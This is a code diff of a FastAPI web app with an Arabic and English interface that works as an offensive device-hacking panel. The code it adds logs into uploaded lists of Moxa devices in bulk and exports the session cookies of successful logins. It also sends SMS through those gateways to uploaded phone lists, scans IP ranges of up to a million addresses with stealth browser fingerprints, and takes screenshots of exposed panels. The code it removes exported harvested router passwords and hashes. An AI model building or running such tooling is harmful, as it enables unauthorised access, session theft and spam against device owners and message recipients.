-async function loadDlinkHistory(){try{const r=await fetch('/dlink-jobs');const d=await r.json();const el=document.getElementById('dlinkHistory');const tb=document.querySelector('#dlinkHistoryTable tbody');if(!d.jobs||!d.jobs.length){el.style.display='none';return;}el.style.display='block';tb.innerHTML='';d.jobs.slice(0,15).forEach(j=>{const dt=new Date(j.created_at||Date.now()).toLocaleString('ar-EG');const btn='<button data-jobid="'+j.job_id+'" data-jobtype="dlink" style="padding:4px 12px;font-size:11px;background:rgba(239,68,68,.2);border:1px solid #ef4444;color:#f87171;border-radius:6px;cursor:pointer;">عرض</button>';tb.innerHTML+='<tr><td style="font-size:11px">'+dt+'</td><td>'+j.status+'</td><td>'+j.success_count+'/'+j.total+'</td><td>'+j.done+'/'+j.total+'</td><td>'+btn+'</td></tr>';});}catch(e){console.error(e);}}
-function viewDlinkJob(id){currentDlinkJob=id;localStorage.setItem('dlinkJob',id);document.getElementById('dlinkResultsContainer').style.display='block';fetchDlinkStatus();if(!dlinkPollTimer)dlinkPollTimer=setInterval(fetchDlinkStatus,2000);}
+  form.addEventListener('submit', async function(e){
+    e.preventDefault();
+    btn.disabled = true; st.style.display='block'; st.textContent='📤 Starting...';
+    var fd = new FormData();
+    fd.append('start_ip', document.getElementById('range_start').value);
+    fd.append('end_ip', document.getElementById('range_end').value || '');
+    fd.append('port', document.getElementById('range_port').value);
+    fd.append('batch_size', document.getElementById('range_batch').value);
+    fd.append('concurrency', document.getElementById('range_conc').value);
+    try{
+      var r = await fetch('/start-range', {method:'POST', body:fd});
+      var d = await r.json();
+      if(!r.ok) throw new Error(d.detail || 'Error');
+      current = d.job_id; localStorage.setItem('rangeJob', d.job_id);
+      st.textContent = '✅ Started';
+      rc.style.display = 'block';
+      if(timer) clearInterval(timer);
+      timer = setInterval(fetch, 2000); fetch();
+    }catch(err){ st.textContent = '❌ ' + err.message; btn.disabled = false; }
+  });
 
-document.addEventListener('DOMContentLoaded',()=>{loadDlinkHistory();const s=localStorage.getItem('dlinkJob');if(s){currentDlinkJob=s;document.getElementById('dlinkResultsContainer').style.display='block';fetchDlinkStatus();dlinkPollTimer=setInterval(fetchDlinkStatus,2000);}setInterval(loadDlinkHistory,30000);});
+  document.getElementById('rangeContinueBtn').addEventListener('click', async function(){
+    if(!current) return;
+    this.disabled = true;
+    try{
+      var r = await fetch('/continue-range/' + current, {method:'POST'});
+      var d = await r.json();
+      if(!r.ok) throw new Error(d.detail || 'Error');
+      if(timer) clearInterval(timer);
+      timer = setInterval(fetch, 2000); fetch();
+    }catch(err){ alert('Error: ' + err.message); this.disabled = false; }
+  });
 
-// ===== LUCI =====
-const luciForm=document.getElementById('luciForm'),luciStatus=document.getElementById('luciStatus'),luciResultsContainer=document.getElementById('luciResultsContainer');
-let currentLuciJob=null,luciPollTimer=null;
-luciForm.addEventListener('submit',async e=>{e.preventDefault();const btn=document.getElementById('luciBtn');btn.disabled=true;luciStatus.style.display='block';luciStatus.textContent='📤 جاري الرفع...';const fd=new FormData();fd.append('file',document.getElementById('luci_file').files[0]);fd.append('timeout',document.getElementById('luci_timeout').value);try{const r=await fetch('/start-luci',{method:'POST',body:fd});const d=await r.json();if(!r.ok)throw new Error(d.detail||'خطأ');currentLuciJob=d.job_id;localStorage.setItem('luciJob',d.job_id);luciStatus.textContent='✅ بدأ الفحص ('+d.total+' هدف)';luciResultsContainer.style.display='block';luciPollTimer=setInterval(fetchLuciStatus,2000);}catch(err){luciStatus.textContent='❌ '+err.message;btn.disabled=false;}});
-async function fetchLuciStatus(){if(!currentLuciJob)return;try{const r=await fetch('/status-luci/'+currentLuciJob);const d=await r.json();if(d.detail){clearInterval(luciPollTimer);return;}const pct=d.total?Math.round(d.done/d.total*100):0;document.getElementById('luciProgressBar').style.width=pct+'%';document.getElementById('luciProgressText').textContent=d.done+' / '+d.total+' ('+pct+'%) — '+d.status;const tb=document.querySelector('#luciResultsTable tbody');tb.innerHTML='';let sc=0;d.results.slice().reverse().forEach((x,i)=>{if(x.vulnerable)sc++;let b=x.vulnerable?'<span class="badge badge-success">مصاب</span>':'<span class="badge badge-fail">سليم</span>';var pwdCell = x.password ? '<span style="color:#34d399;font-weight:700">'+x.password+'</span>' : (x.hash ? '<span style="color:#f59e0b;font-size:10px">[hash]</span>' : '-');
-tb.innerHTML+='<tr><td>'+(d.results.length-i)+'</td><td dir="ltr">'+x.target+'</td><td dir="ltr">'+(x.model||'-')+'</td><td dir="ltr">'+(x.firmware||'-')+'</td><td dir="ltr">'+(x.username||'-')+'</td><td dir="ltr">'+pwdCell+'</td><td dir="ltr" style="font-size:9px;color:#a78bfa;max-width:120px;overflow:hidden;text-overflow:ellipsis">'+(x.hash||'-')+'</td><td dir="ltr" style="font-size:10px">'+(x.source||'-')+'</td><td>'+b+'</td></tr>';});document.getElementById('luciSuccessBadge').textContent='✅ مصاب: '+sc;document.getElementById('luciFailBadge').textContent='❌ سليم: '+((d.done||0)-sc);document.getElementById('luciTotalBadge').textContent='📊 الإجمالي: '+(d.total||0);if(sc>0){const dl=document.getElementById('luciDownloadLink');dl.style.display='block';dl.href='/download-luci/'+currentLuciJob;}if(['completed','error','stopped'].includes(d.status)){clearInterval(luciPollTimer);luciPollTimer=null;document.getElementById('luciBtn').disabled=false;loadLuciHistory();}}catch(e){console.error(e);}}
-async function loadLuciHistory(){try{const r=await fetch('/luci-jobs');const d=await r.json();const el=document.getElementById('luciHistory');const tb=document.querySelector('#luciHistoryTable tbody');if(!d.jobs||!d.jobs.length){el.style.display='none';return;}el.style.display='block';tb.innerHTML='';d.jobs.slice(0,15).forEach(j=>{const dt=new Date(j.created_at||Date.now()).toLocaleString('ar-EG');const btn='<button data-jobid="'+j.job_id+'" data-jobtype="luci" style="padding:4px 12px;font-size:11px;background:rgba(139,92,246,.2);border:1px solid #8b5cf6;color:#a78bfa;border-radius:6px;cursor:pointer;">عرض</button>';tb.innerHTML+='<tr><td style="font-size:11px">'+dt+'</td><td>'+j.status+'</td><td>'+j.success_count+'/'+j.total+'</td><td>'+j.done+'/'+j.total+'</td><td>'+btn+'</td></tr>';});}catch(e){console.error(e);}}
-function viewLuciJob(id){currentLuciJob=id;localStorage.setItem('luciJob',id);document.getElementById('luciResultsContainer').style.display='block';fetchLuciStatus();if(!luciPollTimer)luciPollTimer=setInterval(fetchLuciStatus,2000);}
-document.addEventListener('DOMContentLoaded',()=>{loadLuciHistory();const s=localStorage.getItem('luciJob');if(s){currentLuciJob=s;document.getElementById('luciResultsContainer').style.display='block';fetchLuciStatus();luciPollTimer=setInterval(fetchLuciStatus,2000);}setInterval(loadLuciHistory,30000);});
+  async function fetch(){
+    if(!current) return;
+    try{
+      var r = await fetch('/status-range/' + current);
+      var d = await r.json();
+      if(d.detail){ clearInterval(timer); return; }
+      var results = d.results || [];
+      var ok = 0, fail = 0;
+      results.forEach(function(x){ if(x.status === 'ok') ok++; else fail++; });
+      document.getElementById('rangeProgressText').textContent =
+        'Status: ' + d.status + ' | Processed: ' + d.processed + ' | Last IP: ' + (d.last_ip||'-') + ' | Batch #' + (d.batch_number||0);
+      document.getElementById('rangeOkBadge').textContent = '✅ OK: ' + ok;
+      document.getElementById('rangeFailBadge').textContent = '❌ Fail: ' + fail;
+      document.getElementById('rangeTotalBadge').textContent = '📊 Total: ' + results.length;
 
+      var html = '';
+      results.slice(-200).reverse().forEach(function(x, i){
+        var b = x.status === 'ok' ? '<span class="badge badge-success">OK</span>' : '<span class="badge badge-fail">FAIL</span>';
+        var shot = x.has_screenshot ? '<a href="/range-screenshot/' + current + '/' + x.ip + '/' + x.port + '" target="_blank" style="color:#38bdf8">📸</a>' : '-';
+        var srv = (x.server || '').replace(/[<>]/g,'').substring(0,40);
+        var ttl = (x.title || '').replace(/[<>]/g,'').substring(0,50);
+        html += '<tr><td>' + (results.length - i) + '</td><td dir="ltr">' + x.ip + '</td><td dir="ltr">' + x.port + '</td><td dir="ltr" style="font-size:11px">' + (srv||'-') + '</td><td dir="ltr" style="font-size:11px">' + (ttl||'-') + '</td><td>' + b + '</td><td>' + shot + '</td></tr>';
+      });
+      document.querySelector('#rangeResultsTable tbody').innerHTML = html;
 
-// Event delegation (يحل مشكلة escaping onclick)
-document.addEventListener('click', function(e) {
-  var el = e.target.closest('button[data-jobid]');
-  if(!el) return;
-  var jid = el.getAttribute('data-jobid');
-  var jtype = el.getAttribute('data-jobtype');
-  if(jtype === 'dlink' && typeof viewDlinkJob === 'function') viewDlinkJob(jid);
-  else if(jtype === 'luci' && typeof viewLuciJob === 'function') viewLuciJob(jid);
-});
-</script></body></html>"""
+      var dl = document.getElementById('rangeDownloadLink');
+      if(dl && results.length > 0){ dl.style.display = 'block'; dl.href = '/download-range/' + current; }
+
+      var cb = document.getElementById('rangeContinueBtn');
+      if(cb){
+        if(d.status === 'paused'){ cb.style.display = 'block'; cb.disabled = false; }
+        else { cb.style.display = 'none'; }
+      }
+      if(d.status === 'completed' || d.status === 'error'){
+        clearInterval(timer); btn.disabled = false;
+      }
+    }catch(e){ console.error(e); }
+  }
+  var saved = localStorage.getItem('rangeJob');
+  if(saved){ current = saved; rc.style.display='block'; fetch(); timer = setInterval(fetch, 2000); }
+})();
+</script>
+</body></html>"""
 
 @app.get("/", response_class=HTMLResponse)
 async def index(): return INDEX_HTML
 
 @app.get("/health")
-async def health(): return {"status":"ok"}
+async def health():
+    return {"status": "ok", "features": ["moxa-login", "moxa-sms", "inspector", "ip-range"]}
 
-
-
-# ========== LUCI ROUTES ==========
-LUCI_JOBS = _load(os.path.join(BASE_TMP, "luci_jobs.json"))
-def _save_luci(): _save(os.path.join(BASE_TMP, "luci_jobs.json"), LUCI_JOBS)
-
-@app.post("/start-luci")
-async def start_luci(file: UploadFile = File(...), timeout: int = Form(8)):
-    raw = await file.read()
-    lines = [ln.strip() for ln in raw.decode("utf-8", "ignore").splitlines() if ln.strip() and not ln.startswith("#")]
-    targets = []
-    for ln in lines:
-        if ":" in ln:
-            h, p = ln.rsplit(":", 1)
-            try: targets.append((h.strip(), int(p)))
-            except ValueError: targets.append((ln, None))
-        else:
-            targets.append((ln, None))
-    if not targets: raise HTTPException(400, "الملف فارغ")
-    jid = str(uuid.uuid4())[:8]
-    LUCI_JOBS[jid] = {"status":"running","total":len(targets),"done":0,"results":[],"success_count":0,
-                      "created_at":datetime.utcnow().isoformat()}
-    _save_luci()
-    asyncio.create_task(run_luci_job(jid, targets, timeout))
-    return {"job_id": jid, "total": len(targets)}
-
-@app.get("/status-luci/{jid}")
-async def status_luci(jid: str):
-    if jid not in LUCI_JOBS: raise HTTPException(404)
-    return LUCI_JOBS[jid]
-
-@app.get("/luci-jobs")
-async def luci_jobs():
-    items = [{"job_id":k,"status":v.get("status",""),"total":v.get("total",0),
-              "done":v.get("done",0),"success_count":v.get("success_count",0),
-              "created_at":v.get("created_at","")} for k,v in LUCI_JOBS.items()]
-    items.sort(key=lambda x: x.get("created_at",""), reverse=True)
-    return {"jobs": items}
-
-@app.get("/download-luci/{jid}")
-async def download_luci(jid: str):
-    job = LUCI_JOBS.get(jid)
-    if not job: raise HTTPException(404)
-    buf = io.StringIO(); w = csv.writer(buf)
-    w.writerow(["Target","Model","Firmware","Username","Password","Source","Reason"])
-    n = 0
-    for r in job["results"]:
-        if r.get("vulnerable"):
-            w.writerow([r.get("target",""),r.get("model",""),r.get("firmware",""),r.get("username",""),
-                        r.get("password",""),r.get("source",""),r.get("reason","")]); n += 1
-    if n == 0: raise HTTPException(400, "لا توجد نتائج ناجحة")
-    buf.seek(0)
-    return StreamingResponse(iter([buf.getvalue()]), media_type="text/csv",
-                             headers={"Content-Disposition": f'attachment; filename="luci_success_{jid}.csv"'})
-
-async def run_luci_job(jid, targets, timeout):
-    job = LUCI_JOBS[jid]
-    sem = asyncio.Semaphore(8)
-    async def one(item):
-        async with sem:
-            host, port = item
-            res = await asyncio.to_thread(_luci_scan, host, port, timeout)
-            job["results"].append(res)
-            job["done"] += 1
-            if res.get("vulnerable"): job["success_count"] = job.get("success_count",0) + 1
-            _save_luci()
-    try:
-        await asyncio.gather(*[one(t) for t in targets])
-        job["status"] = "completed"
-    except Exception as e:
-        job["status"] = "error"; job["error"] = str(e)[:200]
-    _save_luci()
-
-# ===== MOXA (مبسط، أبقِ نسختك الكاملة إن أردت) =====
-MOXA_JOBS = _load(os.path.join(BASE_TMP,"moxa_jobs.json"))
-def _save_moxa(): _save(os.path.join(BASE_TMP,"moxa_jobs.json"), MOXA_JOBS)
-
+# ========== MOXA LOGIN ==========
 @app.post("/start-moxa")
 async def start_moxa(file: UploadFile = File(...), user: str = Form(...), password: str = Form(...)):
     raw = await file.read()
     targets = [ln.strip() for ln in raw.decode("utf-8","ignore").splitlines() if ln.strip() and not ln.startswith("#")]
-    if not targets: raise HTTPException(400,"الملف فارغ")
+    if not targets: raise HTTPException(400, "Empty file")
     jid = str(uuid.uuid4())[:8]
-    MOXA_JOBS[jid] = {"status":"running","total":len(targets),"done":0,"results":[],"success_count":0,"created_at":datetime.utcnow().isoformat()}
+    MOXA_JOBS[jid] = {"status":"running","total":len(targets),"done":0,"results":[],"success_count":0,"created_at":datetime.utcnow().isoformat(),"user":user}
     _save_moxa()
-    asyncio.create_task(run_moxa_job(jid, targets, user, password))
-    return {"job_id":jid,"total":len(targets)}
+    asyncio.create_task(_run_moxa(jid, targets, user, password))
+    return {"job_id": jid, "total": len(targets)}
 
 @app.get("/status-moxa/{jid}")
 async def status_moxa(jid: str):
     if jid not in MOXA_JOBS: raise HTTPException(404)
     return MOXA_JOBS[jid]
 
-async def run_moxa_job(jid, targets, user, pw):
+@app.get("/download-moxa/{jid}")
+async def download_moxa(jid: str):
+    job = MOXA_JOBS.get(jid)
+    if not job: raise HTTPException(404)
+    buf = io.StringIO(); w = csv.writer(buf)
+    w.writerow(["Target","Status","Reason","Cookies"])
+    n = 0
+    for r in job["results"]:
+        if r.get("status") == "success":
+            w.writerow([r.get("target",""), r.get("status",""), r.get("reason",""), r.get("cookies","")]); n += 1
+    if n == 0: raise HTTPException(400, "No successful results")
+    buf.seek(0)
+    return StreamingResponse(iter([buf.getvalue()]), media_type="text/csv", headers={"Content-Disposition": f'attachment; filename="moxa_success_{jid}.csv"'})
+
+async def _run_moxa(jid, targets, user, password):
     job = MOXA_JOBS[jid]
     try:
         async with async_playwright() as p:
             browser = await p.chromium.launch(headless=True, args=["--no-sandbox","--disable-dev-shm-usage"])
-            for t in targets:
-                res = {"target":t,"status":"failed","reason":""}
-                try:
-                    ctx = await browser.new_context(ignore_https_errors=True)
-                    page = await ctx.new_page()
-                    base = t if t.startswith("http") else f"http://{t}"
-                    await page.goto(f"{base}/Login.asp", wait_until="networkidle", timeout=15000)
-                    await page.fill('input[name="Username"]', user)
-                    await page.fill('input[name="Password"]', pw)
-                    await page.click('input[name="Submit"]')
-                    await page.wait_for_load_state("networkidle", timeout=15000)
-                    await page.goto(f"{base}/home.asp", wait_until="networkidle", timeout=15000)
-                    if "toplogo" in (await page.content()) and "InputPassword" not in (await page.content()):
-                        res["status"]="success"; res["reason"]="Login Successful"
-                    else: res["reason"]="Wrong credentials"
-                    await ctx.close()
-                except Exception as e: res["reason"]=str(e)[:100]
-                job["results"].append(res); job["done"]+=1
-                job["success_count"]=sum(1 for r in job["results"] if r["status"]=="success")
-                _save_moxa()
-            await browser.close()
-        job["status"]="completed"
+            try:
+                for t in targets:
+                    res = await _moxa_login_one(browser, t, user, password)
+                    job["results"].append(res); job["done"] += 1
+                    job["success_count"] = sum(1 for r in job["results"] if r.get("status") == "success")
+                    _save_moxa()
+            finally:
+                await browser.close()
+        job["status"] = "completed"
     except Exception as e:
-        job["status"]="error"; job["error"]=str(e)[:200]
+        job["status"] = "error"; job["error"] = str(e)[:200]
     _save_moxa()
 
-# ===== INSPECT =====
-@app.get("/inspect", response_class=HTMLResponse)
-async def inspect(url: str = ""):
+async def _moxa_login_one(browser, target, user, pw, timeout=15000):
+    res = {"target": target, "status": "failed", "reason": "", "cookies": ""}
+    scheme = "http"; host = target
+    if target.startswith("https://"): scheme = "https"; host = target.replace("https://","").split("/")[0]
+    elif target.startswith("http://"): host = target.replace("http://","").split("/")[0]
+    base = f"{scheme}://{host}"
+    ctx = None
+    try:
+        ctx = await browser.new_context(ignore_https_errors=True)
+        page = await ctx.new_page()
+        await page.goto(f"{base}/Login.asp", wait_until="networkidle", timeout=timeout)
+        await page.fill('input[name="Username"]', user)
+        await page.fill('input[name="Password"]', pw)
+        await page.click('input[name="Submit"]')
+        await page.wait_for_load_state("networkidle", timeout=timeout)
+        await page.goto(f"{base}/home.asp", wait_until="networkidle", timeout=timeout)
+        content = await page.content()
+        if "toplogo" in content and "InputPassword" not in content:
+            res["status"] = "success"; res["reason"] = "Login Successful"
+            res["cookies"] = json.dumps(await ctx.cookies())
+        else:
+            res["reason"] = "Wrong credentials or blocked"
+    except Exception as e:
+        res["reason"] = str(e)[:100]
+    finally:
+        if ctx:
+            try: await ctx.close()
+            except Exception: pass
+    return res
+
+# ========== MOXA SMS ==========
+@app.post("/start-moxa-sms")
+async def start_moxa_sms(targets: UploadFile = File(...), phones: UploadFile = File(...), msg_file: UploadFile = File(None), msg_text: str = Form(""), user: str = Form(...), password: str = Form(...), delay: int = Form(10)):
+    t_list = [ln.strip() for ln in (await targets.read()).decode("utf-8","ignore").splitlines() if ln.strip() and not ln.startswith("#")]
+    p_list = [ln.strip() for ln in (await phones.read()).decode("utf-8","ignore").splitlines() if ln.strip() and not ln.startswith("#")]
+    messages = []
+    if msg_file and msg_file.filename:
+        messages = [ln.strip() for ln in (await msg_file.read()).decode("utf-8","ignore").splitlines() if ln.strip()]
+    if not messages and msg_text.strip():
+        messages = [msg_text.strip()]
+    if not t_list or not p_list or not messages:
+        raise HTTPException(400, "Missing data: targets/phones/message")
+    tasks = []
+    for t in t_list:
+        for ph in p_list:
+            tasks.append((t, ph, messages[len(tasks) % len(messages)]))
+    jid = str(uuid.uuid4())[:8]
+    MOXA_SMS_JOBS[jid] = {"status":"running","total":len(tasks),"done":0,"results":[],"success_count":0,"created_at":datetime.utcnow().isoformat(),"user":user}
+    _save_moxa_sms()
+    asyncio.create_task(_run_moxa_sms(jid, tasks, user, password, delay))
+    return {"job_id": jid, "total": len(tasks)}
+
+@app.get("/status-moxa-sms/{jid}")
+async def status_moxa_sms(jid: str):
+    if jid not in MOXA_SMS_JOBS: raise HTTPException(404)
+    return MOXA_SMS_JOBS[jid]
+
+async def _run_moxa_sms(jid, tasks, user, password, delay):
+    job = MOXA_SMS_JOBS[jid]
     try:
         async with async_playwright() as p:
             browser = await p.chromium.launch(headless=True, args=["--no-sandbox","--disable-dev-shm-usage"])
-            ctx = await browser.new_context(ignore_https_errors=True)
-            page = await ctx.new_page()
-            await page.goto(url if url.startswith("http") else "https://"+url, wait_until="domcontentloaded", timeout=30000)
-            title = await page.title()
-            shot = base64.b64encode(await page.screenshot()).decode()
-            await browser.close()
-            return f"<html dir='rtl'><body style='background:#0f172a;color:#e2e8f0;padding:20px'><h1>Title: {title}</h1><img src='data:image/png;base64,{shot}' style='max-width:100%'/></body></html>"
+            try:
+                for target, phone, msg in tasks:
+                    res = await _moxa_send_one(browser, target, user, password, phone, msg)
+                    job["results"].append(res); job["done"] += 1
+                    job["success_count"] = sum(1 for r in job["results"] if r.get("status") == "success")
+                    _save_moxa_sms()
+                    await asyncio.sleep(delay)
+            finally:
+                await browser.close()
+        job["status"] = "completed"
     except Exception as e:
-        return f"<html><body style='color:red'>Error: {e}</body></html>"
+        job["status"] = "error"; job["error"] = str(e)[:200]
+    _save_moxa_sms()
+
+async def _moxa_send_one(browser, target, user, pw, phone, msg, timeout=20000):
+    res = {"target": target, "phone": phone, "status": "failed", "reason": ""}
+    scheme = "http"; host = target
+    if target.startswith("https://"): scheme = "https"; host = target.replace("https://","").split("/")[0]
+    elif target.startswith("http://"): host = target.replace("http://","").split("/")[0]
+    base = f"{scheme}://{host}"
+    ctx = None
+    try:
+        ctx = await browser.new_context(ignore_https_errors=True)
+        page = await ctx.new_page()
+        await page.goto(f"{base}/Login.asp", wait_until="domcontentloaded", timeout=timeout)
+        await page.fill('input[name="Username"]', user)
+        await page.fill('input[name="Password"]', pw)
+        await page.click('input[name="Submit"]')
+        await page.wait_for_load_state("networkidle", timeout=timeout)
+        await page.goto(f"{base}/manualSMS.asp", wait_until="domcontentloaded", timeout=timeout)
+        await page.wait_for_timeout(1000)
+        if "Login.asp" in page.url or "InputPassword" in await page.content():
+            res["reason"] = "Session failed"; return res
+        filled = False
+        for sel in ['input[name="PhoneNumber"]','input[name="PhoneNo"]','input[name="Phone"]','input[name*="phone" i]','input[type="text"]']:
+            el = await page.query_selector(sel)
+            if el and await el.is_visible():
+                await el.click(); await page.keyboard.type(phone, delay=100); filled = True; break
+        if not filled: res["reason"] = "Phone field not found"; return res
+        filled = False
+        for sel in ['textarea[name="Message"]','textarea[name="Content"]','textarea[name="SMSContent"]','textarea','input[name="Message"]']:
+            el = await page.query_selector(sel)
+            if el and await el.is_visible():
+                await el.click(); await page.keyboard.type(msg, delay=50); filled = True; break
+        if not filled: res["reason"] = "Message field not found"; return res
+        clicked = False
+        for sel in ['input[name="Submit"]','input[type="submit"]','button:has-text("Send")','input[value*="Send" i]']:
+            el = await page.query_selector(sel)
+            if el and await el.is_visible(): await el.click(); clicked = True; break
+        if not clicked: res["reason"] = "Send button not found"; return res
+        await page.wait_for_load_state("networkidle", timeout=timeout)
+        await page.wait_for_timeout(2000)
+        nc = await page.content()
+        if "success" in nc.lower() or "sent" in nc.lower() or "manualSMS.asp" in page.url:
+            res["status"] = "success"; res["reason"] = "SMS Sent"
+        else: res["reason"] = "Unknown response"
+    except Exception as e:
+        res["reason"] = str(e)[:100]
+    finally:
+        if ctx:
+            try: await ctx.close()
+            except Exception: pass
+    return res
+
+# ========== INSPECT SINGLE ==========
+@app.get("/inspect", response_class=HTMLResponse)
+async def inspect(url: str = ""):
+    url = url.strip()
+    if not url.startswith(("http://","https://")):
+        url = "https://" + url if not url.startswith("//") else "https:" + url
+    try:
+        async with async_playwright() as p:
+            browser = await p.chromium.launch(headless=True, args=["--no-sandbox","--disable-dev-shm-usage","--disable-gpu"])
+            try:
+                if get_fingerprint:
+                    fp = get_fingerprint()
+                    ctx = await browser.new_context(user_agent=fp["user_agent"], viewport=fp["viewport"], locale=fp["locale"], timezone_id=fp["timezone"], ignore_https_errors=True)
+                else:
+                    ctx = await browser.new_context(ignore_https_errors=True)
+                if STEALTH_JS:
+                    try: await ctx.add_init_script(STEALTH_JS)
+                    except Exception: pass
+                page = await ctx.new_page()
+                response = await page.goto(url, wait_until="domcontentloaded", timeout=45000)
+                await page.wait_for_timeout(3000)
+                info = await page.evaluate("""() => {
+                    const v = el => !!(el.offsetWidth || el.offsetHeight);
+                    return {title: document.title, url: location.href,
+                        inputs: [...document.querySelectorAll('input, button, select, textarea')].filter(v).map(el => ({tag: el.tagName.toLowerCase(), type: el.type||'', name: el.name||'', id: el.id||'', placeholder: el.placeholder||'', text: (el.innerText||'').trim().slice(0,80), aria: el.getAttribute('aria-label')||''}))};
+                }""")
+                server = ""; status_code = 0
+                if response:
+                    status_code = response.status
+                    try:
+                        for k, v in (response.headers or {}).items():
+                            if k.lower() == "server": server = str(v)[:80]; break
+                    except Exception: pass
+                shot = await page.screenshot()
+                info["screenshot_b64"] = base64.b64encode(shot).decode()
+                info["server"] = server; info["http_status"] = status_code
+                rows = "".join(f"<tr><td>{i+1}</td><td>{f['tag']}</td><td>{f['type']}</td><td>{f['name']}</td><td>{f['id']}</td><td>{f['placeholder']}</td><td>{f['text']}</td><td>{f['aria']}</td></tr>" for i, f in enumerate(info["inputs"]))
+                return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Inspect</title><style>body{{font-family:system-ui;background:#0f172a;color:#e2e8f0;padding:24px;max-width:1100px;margin:auto}}h1,h2{{color:#38bdf8}}table{{width:100%;border-collapse:collapse;font-size:12px;margin:12px 0}}th,td{{padding:6px;border-bottom:1px solid #334155;text-align:right}}th{{color:#38bdf8}}code{{background:#1e293b;padding:2px 6px;border-radius:4px}}a{{color:#38bdf8}}</style></head><body><h1>🕵️ Inspection Result</h1><p><b>URL:</b> <code>{info['url']}</code></p><p><b>Title:</b> <code>{info['title']}</code></p><p><b>Server:</b> <code>{info['server'] or '-'}</code></p><p><b>HTTP Status:</b> <code>{info['http_status']}</code></p><img src="data:image/png;base64,{info['screenshot_b64']}" style="max-width:100%;border-radius:8px"><h2>🔍 Fields ({len(info['inputs'])})</h2><table><thead><tr><th>#</th><th>tag</th><th>type</th><th>name</th><th>id</th><th>placeholder</th><th>text</th><th>aria</th></tr></thead><tbody>{rows}</tbody></table><p><a href="/">← Back</a></p></body></html>"""
+            finally:
+                await browser.close()
+    except Exception as e:
+        return f"""<!DOCTYPE html><html dir="rtl"><head><meta charset="utf-8"><title>Error</title><style>body{{font-family:system-ui;background:#0f172a;color:#f87171;padding:40px;max-width:800px;margin:auto}}pre{{background:#1e293b;padding:20px;border-radius:10px;border:1px solid #ef4444;color:#e2e8f0;white-space:pre-wrap}}a{{color:#38bdf8}}</style></head><body><h1>❌ Error</h1><pre dir="ltr" style="text-align:left">{str(e)[:1000]}</pre><p><a href="/">← Back</a></p></body></html>"""
+
+# ========== IP RANGE SCANNER ==========
+def _ip_to_int(ip):
+    parts = ip.strip().split(".")
+    if len(parts) != 4: raise ValueError("Invalid IPv4")
+    nums = [int(p) for p in parts]
+    if any(n < 0 or n > 255 for n in nums): raise ValueError("Octet out of range")
+    return (nums[0]<<24) | (nums[1]<<16) | (nums[2]<<8) | nums[3]
+
+def _int_to_ip(n):
+    return f"{(n>>24)&0xFF}.{(n>>16)&0xFF}.{(n>>8)&0xFF}.{n&0xFF}"
+
+def _quick_port_check(ip, port, timeout=2):
+    try:
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(timeout)
+        result = sock.connect_ex((ip, port))
+        sock.close()
+        return result == 0
+    except Exception:
+        return False
+
+async def _scan_one_range(browser, jid, ip, port, timeout=10000):
+    res = {"ip": ip, "port": port, "server": "", "title": "", "http_status": 0, "status": "failed", "reason": "", "has_screenshot": False}
+    alive = await asyncio.to_thread(_quick_port_check, ip, port, 2)
+    if not alive:
+        res["reason"] = "port closed"; return res
+    ctx = None
+    try:
+        ctx = await browser.new_context(ignore_https_errors=True, viewport={"width": 1280, "height": 720}, user_agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0 Safari/537.36")
+        page = await ctx.new_page()
+        url = f"https://{ip}:{port}" if port == 443 else f"http://{ip}:{port}"
+        response = None
+        try:
+            response = await page.goto(url, wait_until="domcontentloaded", timeout=timeout)
+        except Exception as e:
+            res["reason"] = str(e)[:80]; return res
+        if response:
+            res["http_status"] = response.status
+            try:
+                for k, v in (response.headers or {}).items():
+                    if k.lower() == "server": res["server"] = str(v)[:80]; break
+            except Exception: pass
+        try: res["title"] = (await page.title() or "")[:120]
+        except Exception: pass
+        try:
+            shot_dir = os.path.join(SHOT_DIR, "range_" + jid)
+            os.makedirs(shot_dir, exist_ok=True)
+            fname = f"{ip.replace('.','_')}_{port}.png"
+            await page.screenshot(path=os.path.join(shot_dir, fname), full_page=False)
+            res["has_screenshot"] = True
+        except Exception: pass
+        res["status"] = "ok"
+    except Exception as e:
+        res["reason"] = str(e)[:100]
+    finally:
+        if ctx:
+            try: await ctx.close()
+            except Exception: pass
+    return res
+
+@app.post("/start-range")
+async def start_range(start_ip: str = Form(...), end_ip: str = Form(""), port: int = Form(80), batch_size: int = Form(100), concurrency: int = Form(3)):
+    try:
+        start = _ip_to_int(start_ip)
+        end = _ip_to_int(end_ip) if end_ip.strip() else start + 1000000
+    except Exception as e:
+        raise HTTPException(400, f"Invalid IP: {e}")
+    if end < start: raise HTTPException(400, "end < start")
+    if batch_size < 1 or batch_size > 500: raise HTTPException(400, "batch 1-500")
+    if port < 1 or port > 65535: raise HTTPException(400, "Invalid port")
+    if concurrency < 1 or concurrency > 10: raise HTTPException(400, "concurrency 1-10")
+    jid = str(uuid.uuid4())[:8]
+    RANGE_JOBS[jid] = {"status":"pending","start_ip":start_ip,"end_ip":end_ip or "(unlimited)","port":port,"batch_size":batch_size,"concurrency":concurrency,"start_int":start,"end_int":end,"next_int":start,"last_ip":None,"processed":0,"batch_number":0,"results":[],"created_at":datetime.utcnow().isoformat()}
+    _save_range()
+    asyncio.create_task(_process_range_batch(jid))
+    return {"job_id": jid}
+
+@app.post("/continue-range/{jid}")
+async def continue_range(jid: str):
+    if jid not in RANGE_JOBS: raise HTTPException(404)
+    job = RANGE_JOBS[jid]
+    if job["next_int"] > job["end_int"]: raise HTTPException(400, "Range complete")
+    job["status"] = "pending"
+    _save_range()
+    asyncio.create_task(_process_range_batch(jid))
+    return {"ok": True}
+
+@app.get("/status-range/{jid}")
+async def status_range(jid: str):
+    if jid not in RANGE_JOBS: raise HTTPException(404)
+    return RANGE_JOBS[jid]
+
+@app.get("/range-screenshot/{jid}/{ip}/{port}")
+async def range_screenshot(jid: str, ip: str, port: int):
+    path = os.path.join(SHOT_DIR, "range_" + jid, f"{ip.replace('.','_')}_{port}.png")
+    if not os.path.exists(path): raise HTTPException(404)
+    return FileResponse(path, media_type="image/png")
+
+@app.get("/download-range/{jid}")
+async def download_range(jid: str):
+    job = RANGE_JOBS.get(jid)
+    if not job: raise HTTPException(404)
+    buf = io.StringIO(); w = csv.writer(buf)
+    w.writerow(["IP","Port","Server","Title","HTTP_Status","Status","Reason"])
+    for r in job["results"]:
